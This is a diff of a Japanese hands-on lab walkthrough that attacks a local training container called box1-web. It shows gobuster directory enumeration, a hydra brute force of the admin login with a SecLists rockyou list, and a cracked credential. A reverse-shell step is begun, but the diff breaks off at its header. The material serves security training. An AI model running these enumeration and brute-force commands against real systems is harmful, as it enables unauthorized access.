@@ -1,34 +1,39 @@
 # 01. box1 — gobuster → hydra → アップロード → リバースシェル
 
-> 攻撃箱から対象へは**ホスト名 `box1-web`（ポート80）**で到達。ブラウザ操作は**ホストの `http://localhost:8080`**。
+> 攻撃箱→対象は**ホスト名 `box1-web`（ポート80）**で到達。ブラウザ操作は**ホストの `http://localhost:8080`**。
+> 辞書は SecLists を使う（未取得なら `docs/handson/00-setup.md` の clone を先に）。
 
 ## 0. 準備
 ```bash
 make up
 make attack          # 攻撃箱に入る
+# 初回のみ: SecLists を取得
+git clone --depth 1 https://github.com/danielmiessler/SecLists.git ~/SecLists
 ```
 
 ## 1. ディレクトリ列挙（gobuster）
 ```bash
-gobuster dir -u http://box1-web/ -w ~/wordlists/dirs-common.txt
+gobuster dir -u http://box1-web/ -w ~/SecLists/Discovery/Web-Content/common.txt
 ```
-→ `/admin-login`（ログイン）と `/admin`（要認証）が見える。
+→ `/admin_login`（ログイン）と `/admin`（要認証）が見える。
 
 ## 2. ブルートフォース（hydra）
 ```bash
-hydra -l admin -P ~/wordlists/passwords.txt box1-web \
-  http-post-form "/admin-login/:username=^USER^&password=^PASS^:Invalid credentials"
+# rockyou-50 の場所を確認してから使う
+WL=$(find ~/SecLists -iname 'rockyou-50*.txt' | head -1)
+hydra -l admin -P "$WL" box1-web \
+  http-post-form "/admin_login/:username=^USER^&password=^PASS^:Invalid credentials"
 ```
-→ `admin:summer2024`。
+→ `admin:funfun`。
 
 ## 3. ログイン → アップロード機能
-ブラウザで `http://localhost:8080/admin-login/` にログイン → `/admin/` にアップロードフォーム。
+ブラウザで `http://localhost:8080/admin_login/` にログイン → `/admin/` にアップロードフォーム。
 
-## 4. 追加列挙
+## 4. 追加列挙（任意）
 ```bash
-gobuster dir -u http://box1-web/admin/ -w ~/wordlists/dirs-common.txt
+gobuster dir -u http://box1-web/admin/ -w ~/SecLists/Discovery/Web-Content/common.txt
 ```
-→ `/admin/uploads/`（一覧が見える・未認証で閲覧可）。
+→ `/admin/uploads/`（一覧が見える・未認証で閲覧可）。ダッシュボードのリンクからも辿れる。
 
 ## 5. リバースシェルの設置
 ```bash
